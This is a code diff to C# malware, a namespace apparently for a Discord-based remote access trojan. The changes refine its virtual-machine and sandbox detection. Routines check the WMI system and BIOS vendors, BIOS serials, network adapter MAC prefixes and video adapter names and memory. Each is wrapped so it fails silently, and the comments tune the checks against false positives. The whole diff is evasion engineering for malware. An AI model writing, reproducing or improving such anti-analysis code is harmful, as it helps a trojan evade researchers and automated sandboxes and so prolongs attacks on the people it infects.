@@ -30,18 +30,26 @@ namespace Discord_rat
         public static bool WmiManufacturer()
         {
             string[] bad = { "vmware", "virtualbox", "virtual machine", "hyper-v", "kvm", "qemu", "parallels", "xen", "bochs" };
-            using (ManagementObjectSearcher searcher = new ManagementObjectSearcher(
-                "SELECT Manufacturer, Model FROM Win32_ComputerSystem"))
+            try
             {
-                foreach (ManagementObject system in searcher.Get())
+                using (ManagementObjectSearcher searcher = new ManagementObjectSearcher(
+                    "SELECT Manufacturer, Model FROM Win32_ComputerSystem"))
                 {
-                    using (system)
+                    foreach (ManagementObject system in searcher.Get())
                     {
-                        string combined = (Convert.ToString(system["Manufacturer"]) + " " +
-                                           Convert.ToString(system["Model"])).ToLowerInvariant();
-                        if (bad.Any(token => combined.Contains(token))) return true;
+                        using (system)
+                        {
+                            string combined = (Convert.ToString(system["Manufacturer"]) + " " +
+                                               Convert.ToString(system["Model"])).ToLowerInvariant();
+                            if (bad.Any(token => combined.Contains(token))) return true;
+                        }
                     }
                 }
+            }
+            catch (Exception)
+            {
+                // a locked-down or missing WMI provider cannot report a hit
+                return false;
             }
             return false;
         }
@@ -50,21 +58,29 @@ namespace Discord_rat
         public static bool WmiBios()
         {
             string[] badVendors = { "vmware", "virtualbox", "seabios", "bochs", "innotek", "xen", "qemu", "parallels" };
-            using (ManagementObjectSearcher searcher = new ManagementObjectSearcher(
-                "SELECT Manufacturer, SerialNumber FROM Win32_BIOS"))
+            try
             {
-                foreach (ManagementObject bios in searcher.Get())
+                using (ManagementObjectSearcher searcher = new ManagementObjectSearcher(
+                    "SELECT Manufacturer, SerialNumber FROM Win32_BIOS"))
                 {
-                    using (bios)
+                    foreach (ManagementObject bios in searcher.Get())
                     {
-                        string manufacturer = Convert.ToString(bios["Manufacturer"]).ToLowerInvariant();
-                        string serial = Convert.ToString(bios["SerialNumber"]);
-                        if (badVendors.Any(token => manufacturer.Contains(token))) return true;
-                        if (serial == "0") return true;
-                        if (serial.StartsWith("VMware-", StringComparison.OrdinalIgnoreCase)) return true;
-                        if (serial.StartsWith("VBOX-", StringComparison.OrdinalIgnoreCase)) return true;
+                        using (bios)
+                        {
+                            string manufacturer = Convert.ToString(bios["Manufacturer"]).ToLowerInvariant();
+                            string serial = Convert.ToString(bios["SerialNumber"]);
+                            if (badVendors.Any(token => manufacturer.Contains(token))) return true;
+                            if (serial == "0") return true;
+                            if (serial.StartsWith("VMware-", StringComparison.OrdinalIgnoreCase)) return true;
+                            if (serial.StartsWith("VBOX-", StringComparison.OrdinalIgnoreCase)) return true;
+                        }
                     }
                 }
+            }
+            catch (Exception)
+            {
+                // a locked-down or missing WMI provider cannot report a hit
+                return false;
             }
             return false;
         }
@@ -91,26 +107,35 @@ namespace Discord_rat
             // A single virtual adapter proves nothing: VMware Workstation and Hyper-V both
             // install host-only adapters on physical desktops. The signal is a machine where
             // *every* live adapter carries a virtual OUI, which is what an analysis VM is.
-            int live = 0;
-            foreach (NetworkInterface adapter in NetworkInterface.GetAllNetworkInterfaces())
+            try
             {
-                if (adapter.OperationalStatus != OperationalStatus.Up) continue;
-                if (adapter.NetworkInterfaceType == NetworkInterfaceType.Loopback) continue;
-                byte[] address = adapter.GetPhysicalAddress().GetAddressBytes();
-                if (address.Length < 3) continue;
-                live++;
-                bool virtualOui = false;
-                foreach (byte[] oui in virtualOuis)
+                int live = 0;
+                foreach (NetworkInterface adapter in NetworkInterface.GetAllNetworkInterfaces())
                 {
-                    if (address[0] == oui[0] && address[1] == oui[1] && address[2] == oui[2])
+                    if (adapter.OperationalStatus != OperationalStatus.Up) continue;
+                    if (adapter.NetworkInterfaceType == NetworkInterfaceType.Loopback) continue;
+                    byte[] address = adapter.GetPhysicalAddress().GetAddressBytes();
+                    // an adapter that cannot prove a virtual OUI breaks the all-virtual rule
+                    if (address.Length < 3) return false;
+                    live++;
+                    bool virtualOui = false;
+                    foreach (byte[] oui in virtualOuis)
                     {
-                        virtualOui = true;
-                        break;
+                        if (address[0] == oui[0] && address[1] == oui[1] && address[2] == oui[2])
+                        {
+                            virtualOui = true;
+                            break;
+                        }
                     }
+                    if (!virtualOui) return false;
                 }
-                if (!virtualOui) return false;
+                return live > 0;
             }
-            return live > 0;
+            catch (Exception)
+            {
+                // an unreadable adapter list cannot prove the machine is virtual
+                return false;
+            }
         }
 
         /// <summary>
@@ -196,30 +221,38 @@ namespace Discord_rat
                 "VMware SVGA", "VirtualBox", "Microsoft Basic Render Driver",
                 "Hyper-V Video", "Red Hat QXL", "QEMU"
             };
-            using (ManagementObjectSearcher searcher = new ManagementObjectSearcher(
-                "SELECT Name, AdapterRAM FROM Win32_VideoController"))
+            try
             {
-                foreach (ManagementObject adapter in searcher.Get())
+                using (ManagementObjectSearcher searcher = new ManagementObjectSearcher(
+                    "SELECT Name, AdapterRAM FROM Win32_VideoController"))
                 {
-                    using (adapter)
+                    foreach (ManagementObject adapter in searcher.Get())
                     {
-                        string name = Convert.ToString(adapter["Name"]);
-                        if (virtualGpus.Any(token => name.IndexOf(token, StringComparison.OrdinalIgnoreCase) >= 0))
+                        using (adapter)
                         {
-                            return true;
+                            string name = Convert.ToString(adapter["Name"]);
+                            if (virtualGpus.Any(token => name.IndexOf(token, StringComparison.OrdinalIgnoreCase) >= 0))
+                            {
+                                return true;
+                            }
+                            long vram = 0;
+                            try
+                            {
+                                vram = Convert.ToInt64(adapter["AdapterRAM"] ?? 0);
+                            }
+                            catch (Exception)
+                            {
+                                vram = 0;
+                            }
+                            if (vram > 0 && vram < 32L * 1024 * 1024) return true;
                         }
-                        long vram = 0;
-                        try
-                        {
-                            vram = Convert.ToInt64(adapter["AdapterRAM"] ?? 0);
-                        }
-                        catch (Exception)
-                        {
-                            vram = 0;
-                        }
-                        if (vram > 0 && vram < 32L * 1024 * 1024) return true;
                     }
                 }
+            }
+            catch (Exception)
+            {
+                // a locked-down or missing WMI provider cannot report a hit
+                return false;
             }
             return false;
         }
